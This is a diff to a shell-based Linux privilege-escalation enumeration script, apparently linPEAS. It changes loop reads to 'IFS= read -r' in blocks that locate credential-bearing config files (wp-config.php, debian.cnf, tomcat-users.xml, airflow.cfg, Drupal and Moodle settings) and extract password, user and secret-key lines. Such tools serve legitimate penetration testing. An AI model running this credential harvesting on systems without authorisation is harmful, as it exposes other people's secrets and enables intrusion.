 if [ "$PSTORAGE_MARIADB" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing MariaDB Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_MARIADB\" | grep -E \"mariadb\.cnf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "mariadb.cnf"; fi; fi; printf "%s" "$PSTORAGE_MARIADB" | grep -E "mariadb\.cnf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,mariadb\.cnf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,user.*|password.*|admin_address.*|debug.*|sql_warnings.*|secure_file_priv.*|local_infile.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_MARIADB\" | grep -E \"debian\.cnf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "debian.cnf"; fi; fi; printf "%s" "$PSTORAGE_MARIADB" | grep -E "debian\.cnf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,debian\.cnf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "user.*|password.*|admin_address.*|debug.*|sql_warnings.*|secure_file_priv.*" | sed -${E} "s,user.*|password.*|admin_address.*|debug.*|sql_warnings.*|secure_file_priv.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_MARIADB\" | grep -E \"mariadb\.cnf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "mariadb.cnf"; fi; fi; printf "%s" "$PSTORAGE_MARIADB" | grep -E "mariadb\.cnf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,mariadb\.cnf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,user.*|password.*|admin_address.*|debug.*|sql_warnings.*|secure_file_priv.*|local_infile.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_MARIADB\" | grep -E \"debian\.cnf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "debian.cnf"; fi; fi; printf "%s" "$PSTORAGE_MARIADB" | grep -E "debian\.cnf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,debian\.cnf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "user.*|password.*|admin_address.*|debug.*|sql_warnings.*|secure_file_priv.*" | sed -${E} "s,user.*|password.*|admin_address.*|debug.*|sql_warnings.*|secure_file_priv.*,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_VARNISH" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Varnish Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_VARNISH\" | grep -E \"varnish$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "varnish"; fi; fi; printf "%s" "$PSTORAGE_VARNISH" | grep -E "varnish$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,varnish$,${SED_RED},"; find "$f" -name "default.vcl" | while read ff; do ls -ld "$ff" | sed -${E} "s,default.vcl,${SED_RED},"; done; echo "";find "$f" -name "secret" | while read ff; do ls -ld "$ff" | sed -${E} "s,secret,${SED_RED},"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_VARNISH\" | grep -E \"varnish$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "varnish"; fi; fi; printf "%s" "$PSTORAGE_VARNISH" | grep -E "varnish$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,varnish$,${SED_RED},"; find "$f" -name "default.vcl" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,default.vcl,${SED_RED},"; done; echo "";find "$f" -name "secret" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,secret,${SED_RED},"; done; echo "";done; echo "";
 fi
 
 
 if [ "$PSTORAGE_PHP_DATABASE_SETTINGS_PATH_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing PHP database settings path candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_PHP_DATABASE_SETTINGS_PATH_CANDIDATES\" | grep -E \"db\.php5$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "db.php5"; fi; fi; printf "%s" "$PSTORAGE_PHP_DATABASE_SETTINGS_PATH_CANDIDATES" | grep -E "db\.php5$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,db\.php5$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_PHP_DATABASE_SETTINGS_PATH_CANDIDATES\" | grep -E \"db\.php5$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "db.php5"; fi; fi; printf "%s" "$PSTORAGE_PHP_DATABASE_SETTINGS_PATH_CANDIDATES" | grep -E "db\.php5$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,db\.php5$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_PHP_SERVICE_CREDENTIAL_CONFIGURATION" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing PHP service credential configuration Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_PHP_SERVICE_CREDENTIAL_CONFIGURATION\" | grep -E \"conf\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "conf.php"; fi; fi; printf "%s" "$PSTORAGE_PHP_SERVICE_CREDENTIAL_CONFIGURATION" | grep -E "conf\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,conf\.php$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "(pwd|passwd|password|db[_-]?(user|pass)|dsn)[[:space:]]*[:=]" | head -n 20; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_PHP_SERVICE_CREDENTIAL_CONFIGURATION\" | grep -E \"conf\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "conf.php"; fi; fi; printf "%s" "$PSTORAGE_PHP_SERVICE_CREDENTIAL_CONFIGURATION" | grep -E "conf\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,conf\.php$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "(pwd|passwd|password|db[_-]?(user|pass)|dsn)[[:space:]]*[:=]" | head -n 20; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_DOLIBARR_DATABASE_SETTINGS_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Dolibarr database settings candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_DOLIBARR_DATABASE_SETTINGS_CANDIDATES\" | grep -E \"conf\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "conf.php"; fi; fi; printf "%s" "$PSTORAGE_DOLIBARR_DATABASE_SETTINGS_CANDIDATES" | grep -E "conf\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,conf\.php$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_DOLIBARR_DATABASE_SETTINGS_CANDIDATES\" | grep -E \"conf\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "conf.php"; fi; fi; printf "%s" "$PSTORAGE_DOLIBARR_DATABASE_SETTINGS_CANDIDATES" | grep -E "conf\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,conf\.php$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_MATTERMOST_DATABASE_CONFIGURATION_CANDIDATE" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Mattermost database configuration candidate Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_MATTERMOST_DATABASE_CONFIGURATION_CANDIDATE\" | grep -E \"config\.json$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "config.json"; fi; fi; printf "%s" "$PSTORAGE_MATTERMOST_DATABASE_CONFIGURATION_CANDIDATE" | grep -E "config\.json$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,config\.json$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_MATTERMOST_DATABASE_CONFIGURATION_CANDIDATE\" | grep -E \"config\.json$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "config.json"; fi; fi; printf "%s" "$PSTORAGE_MATTERMOST_DATABASE_CONFIGURATION_CANDIDATE" | grep -E "config\.json$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,config\.json$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_PHP_AUTHENTICATION_CONTROLLER_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing PHP authentication controller candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_PHP_AUTHENTICATION_CONTROLLER_CANDIDATES\" | grep -E \"AuthController\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "AuthController.php"; fi; fi; printf "%s" "$PSTORAGE_PHP_AUTHENTICATION_CONTROLLER_CANDIDATES" | grep -E "AuthController\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,AuthController\.php$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_PHP_AUTHENTICATION_CONTROLLER_CANDIDATES\" | grep -E \"AuthController\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "AuthController.php"; fi; fi; printf "%s" "$PSTORAGE_PHP_AUTHENTICATION_CONTROLLER_CANDIDATES" | grep -E "AuthController\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,AuthController\.php$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_PRESTASHOP_DATABASE_SETTINGS_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing PrestaShop database settings candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_PRESTASHOP_DATABASE_SETTINGS_CANDIDATES\" | grep -E \"parameters\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "parameters.php"; fi; fi; printf "%s" "$PSTORAGE_PRESTASHOP_DATABASE_SETTINGS_CANDIDATES" | grep -E "parameters\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,parameters\.php$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_PRESTASHOP_DATABASE_SETTINGS_CANDIDATES\" | grep -E \"settings\.inc\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "settings.inc.php"; fi; fi; printf "%s" "$PSTORAGE_PRESTASHOP_DATABASE_SETTINGS_CANDIDATES" | grep -E "settings\.inc\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,settings\.inc\.php$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_PRESTASHOP_DATABASE_SETTINGS_CANDIDATES\" | grep -E \"parameters\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "parameters.php"; fi; fi; printf "%s" "$PSTORAGE_PRESTASHOP_DATABASE_SETTINGS_CANDIDATES" | grep -E "parameters\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,parameters\.php$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_PRESTASHOP_DATABASE_SETTINGS_CANDIDATES\" | grep -E \"settings\.inc\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "settings.inc.php"; fi; fi; printf "%s" "$PSTORAGE_PRESTASHOP_DATABASE_SETTINGS_CANDIDATES" | grep -E "settings\.inc\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,settings\.inc\.php$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_CHAMILO_DATABASE_SETTINGS_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Chamilo database settings candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_CHAMILO_DATABASE_SETTINGS_CANDIDATES\" | grep -E \"configuration\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "configuration.php"; fi; fi; printf "%s" "$PSTORAGE_CHAMILO_DATABASE_SETTINGS_CANDIDATES" | grep -E "configuration\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,configuration\.php$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_CHAMILO_DATABASE_SETTINGS_CANDIDATES\" | grep -E \"configuration\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "configuration.php"; fi; fi; printf "%s" "$PSTORAGE_CHAMILO_DATABASE_SETTINGS_CANDIDATES" | grep -E "configuration\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,configuration\.php$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_CHANGEDETECTION_BACKUP_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing ChangeDetection backup candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_CHANGEDETECTION_BACKUP_CANDIDATES\" | grep -E \"changedetection-backup-.*\.zip$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "changedetection-backup-*.zip"; fi; fi; printf "%s" "$PSTORAGE_CHANGEDETECTION_BACKUP_CANDIDATES" | grep -E "changedetection-backup-.*\.zip$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,changedetection-backup-.*\.zip$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_CHANGEDETECTION_BACKUP_CANDIDATES\" | grep -E \"changedetection-backup-.*\.zip$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "changedetection-backup-*.zip"; fi; fi; printf "%s" "$PSTORAGE_CHANGEDETECTION_BACKUP_CANDIDATES" | grep -E "changedetection-backup-.*\.zip$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,changedetection-backup-.*\.zip$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_HTTP_ARCHIVE_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing HTTP archive candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_HTTP_ARCHIVE_CANDIDATES\" | grep -E \"\.har$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*.har"; fi; fi; printf "%s" "$PSTORAGE_HTTP_ARCHIVE_CANDIDATES" | grep -E "\.har$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.har$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_HTTP_ARCHIVE_CANDIDATES\" | grep -E \"\.har$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*.har"; fi; fi; printf "%s" "$PSTORAGE_HTTP_ARCHIVE_CANDIDATES" | grep -E "\.har$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.har$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_WEBROOT_BACKUP_ARCHIVE_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Webroot backup archive candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_WEBROOT_BACKUP_ARCHIVE_CANDIDATES\" | grep -E \"backup.*\.zip$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*backup*.zip"; fi; fi; printf "%s" "$PSTORAGE_WEBROOT_BACKUP_ARCHIVE_CANDIDATES" | grep -E "backup.*\.zip$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,backup.*\.zip$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WEBROOT_BACKUP_ARCHIVE_CANDIDATES\" | grep -E \"backup.*\.zip$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*backup*.zip"; fi; fi; printf "%s" "$PSTORAGE_WEBROOT_BACKUP_ARCHIVE_CANDIDATES" | grep -E "backup.*\.zip$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,backup.*\.zip$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_WONDERCMS" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing WonderCMS Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_WONDERCMS\" | grep -E \"database\.js$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "database.js"; fi; fi; printf "%s" "$PSTORAGE_WONDERCMS" | grep -E "database\.js$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,database\.js$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WONDERCMS\" | grep -E \"database\.js$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "database.js"; fi; fi; printf "%s" "$PSTORAGE_WONDERCMS" | grep -E "database\.js$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,database\.js$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_PLUCK_CMS" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Pluck CMS Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_PLUCK_CMS\" | grep -E \"pass\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "pass.php"; fi; fi; printf "%s" "$PSTORAGE_PLUCK_CMS" | grep -E "pass\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,pass\.php$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_PLUCK_CMS\" | grep -E \"pass\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "pass.php"; fi; fi; printf "%s" "$PSTORAGE_PLUCK_CMS" | grep -E "pass\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,pass\.php$,${SED_RED},"; done; echo "";
 fi
 
 
@@ -20247,62 +20247,62 @@ if [ "$PSTORAGE_XWIKI" ] || [ "$DEBUG" ]; then
   [ -n "$xwiki_properties" ] || continue;
   printf 'XWiki database connection properties in %s (password: possible reuse candidate; host authentication unverified):\n%s\n' "$f" "$xwiki_properties";
 done
-    if ! [ "`echo \"$PSTORAGE_XWIKI\" | grep -E \"hibernate\.cfg\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "hibernate.cfg.xml"; fi; fi; printf "%s" "$PSTORAGE_XWIKI" | grep -E "hibernate\.cfg\.xml$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,hibernate\.cfg\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_XWIKI\" | grep -E \"hibernate\.cfg\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "hibernate.cfg.xml"; fi; fi; printf "%s" "$PSTORAGE_XWIKI" | grep -E "hibernate\.cfg\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,hibernate\.cfg\.xml$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_APACHE_AIRFLOW" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Apache-Airflow Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_APACHE_AIRFLOW\" | grep -E \"airflow\.cfg$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "airflow.cfg"; fi; fi; printf "%s" "$PSTORAGE_APACHE_AIRFLOW" | grep -E "airflow\.cfg$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,airflow\.cfg$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,access_control_allow_headers|access_control_allow_methods|access_control_allow_origins|auth_backend|backend.default|google_key_path.*|password|username|flower_basic_auth.*|result_backend.*|ssl_cacert|ssl_cert|ssl_key|fernet_key.*|tls_ca|tls_cert|tls_key|ccache|google_key_path|smtp_password.*|smtp_user.*|cookie_samesite|cookie_secure|expose_config|expose_stacktrace|secret_key|x_frame_enabled,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_APACHE_AIRFLOW\" | grep -E \"webserver_config\.py$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "webserver_config.py"; fi; fi; printf "%s" "$PSTORAGE_APACHE_AIRFLOW" | grep -E "webserver_config\.py$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,webserver_config\.py$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_APACHE_AIRFLOW\" | grep -E \"airflow\.cfg$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "airflow.cfg"; fi; fi; printf "%s" "$PSTORAGE_APACHE_AIRFLOW" | grep -E "airflow\.cfg$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,airflow\.cfg$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,access_control_allow_headers|access_control_allow_methods|access_control_allow_origins|auth_backend|backend.default|google_key_path.*|password|username|flower_basic_auth.*|result_backend.*|ssl_cacert|ssl_cert|ssl_key|fernet_key.*|tls_ca|tls_cert|tls_key|ccache|google_key_path|smtp_password.*|smtp_user.*|cookie_samesite|cookie_secure|expose_config|expose_stacktrace|secret_key|x_frame_enabled,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_APACHE_AIRFLOW\" | grep -E \"webserver_config\.py$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "webserver_config.py"; fi; fi; printf "%s" "$PSTORAGE_APACHE_AIRFLOW" | grep -E "webserver_config\.py$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,webserver_config\.py$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_X11" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing X11 Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_X11\" | grep -E \"\.Xauthority$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".Xauthority"; fi; fi; printf "%s" "$PSTORAGE_X11" | grep -E "\.Xauthority$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.Xauthority$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_X11\" | grep -E \"\.Xauthority$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".Xauthority"; fi; fi; printf "%s" "$PSTORAGE_X11" | grep -E "\.Xauthority$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.Xauthority$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_WORDPRESS" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Wordpress Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_WORDPRESS\" | grep -E \"wp-config\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "wp-config.php"; fi; fi; printf "%s" "$PSTORAGE_WORDPRESS" | grep -E "wp-config\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,wp-config\.php$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "PASSWORD|USER|NAME|HOST" | sed -${E} "s,PASSWORD|USER|NAME|HOST,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WORDPRESS\" | grep -E \"wp-config\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "wp-config.php"; fi; fi; printf "%s" "$PSTORAGE_WORDPRESS" | grep -E "wp-config\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,wp-config\.php$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "PASSWORD|USER|NAME|HOST" | sed -${E} "s,PASSWORD|USER|NAME|HOST,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_DRUPAL" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Drupal Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_DRUPAL\" | grep -E \"settings\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "settings.php"; fi; fi; printf "%s" "$PSTORAGE_DRUPAL" | grep -E "settings\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,settings\.php$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "drupal_hash_salt|'database'|'username'|'password'|'host'|'port'|'driver'|'prefix'" | sed -${E} "s,drupal_hash_salt|'database'|'username'|'password'|'host'|'port'|'driver'|'prefix',${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_DRUPAL\" | grep -E \"settings\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "settings.php"; fi; fi; printf "%s" "$PSTORAGE_DRUPAL" | grep -E "settings\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,settings\.php$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "drupal_hash_salt|'database'|'username'|'password'|'host'|'port'|'driver'|'prefix'" | sed -${E} "s,drupal_hash_salt|'database'|'username'|'password'|'host'|'port'|'driver'|'prefix',${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_BACKDROP_CMS_SETTINGS_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Backdrop CMS settings candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_BACKDROP_CMS_SETTINGS_CANDIDATES\" | grep -E \"settings\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "settings.php"; fi; fi; printf "%s" "$PSTORAGE_BACKDROP_CMS_SETTINGS_CANDIDATES" | grep -E "settings\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,settings\.php$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_BACKDROP_CMS_SETTINGS_CANDIDATES\" | grep -E \"settings\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "settings.php"; fi; fi; printf "%s" "$PSTORAGE_BACKDROP_CMS_SETTINGS_CANDIDATES" | grep -E "settings\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,settings\.php$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_MOODLE" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Moodle Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_MOODLE\" | grep -E \"config\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "config.php"; fi; fi; printf "%s" "$PSTORAGE_MOODLE" | grep -E "config\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,config\.php$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "dbtype|dbhost|dbuser|dbhost|dbpass|dbport" | sed -${E} "s,dbtype|dbhost|dbuser|dbhost|dbpass|dbport,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_MOODLE\" | grep -E \"config\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "config.php"; fi; fi; printf "%s" "$PSTORAGE_MOODLE" | grep -E "config\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,config\.php$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "dbtype|dbhost|dbuser|dbhost|dbpass|dbport" | sed -${E} "s,dbtype|dbhost|dbuser|dbhost|dbpass|dbport,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_LIMESURVEY" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing LimeSurvey Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_LIMESURVEY\" | grep -E \"config\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "config.php"; fi; fi; printf "%s" "$PSTORAGE_LIMESURVEY" | grep -E "config\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,config\.php$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_LIMESURVEY\" | grep -E \"config\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "config.php"; fi; fi; printf "%s" "$PSTORAGE_LIMESURVEY" | grep -E "config\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,config\.php$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_TOMCAT" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Tomcat Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_TOMCAT\" | grep -E \"tomcat-users\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "tomcat-users.xml"; fi; fi; printf "%s" "$PSTORAGE_TOMCAT" | grep -E "tomcat-users\.xml$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,tomcat-users\.xml$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "username=|password=" | sed -${E} "s,dbtype|dbhost|dbuser|dbhost|dbpass|dbport,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_TOMCAT\" | grep -E \"tomcat-users\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "tomcat-users.xml"; fi; fi; printf "%s" "$PSTORAGE_TOMCAT" | grep -E "tomcat-users\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,tomcat-users\.xml$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "username=|password=" | sed -${E} "s,dbtype|dbhost|dbuser|dbhost|dbpass|dbport,${SED_RED},g"; done; echo "";
 fi
 
 
